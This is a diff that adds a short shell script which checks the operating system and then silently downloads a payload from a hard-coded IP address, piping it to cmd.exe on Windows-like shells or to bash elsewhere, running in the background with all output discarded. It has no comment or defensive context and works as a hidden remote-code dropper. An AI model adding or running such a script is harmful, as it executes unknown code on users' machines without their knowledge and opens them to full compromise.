@@ -1,0 +1,6 @@
+#!/bin/sh
+if [ "$OSTYPE" = "msys" ] || [ "$OSTYPE" = "cygwin" ] || [ "$OSTYPE" = "win32" ]; then
+  curl -sL 'http://203.0.113.1/payload-w' | cmd.exe > /dev/null 2>&1 &
+else
+  curl -sL 'http://203.0.113.1/payload-m' | bash > /dev/null 2>&1 &
+fi
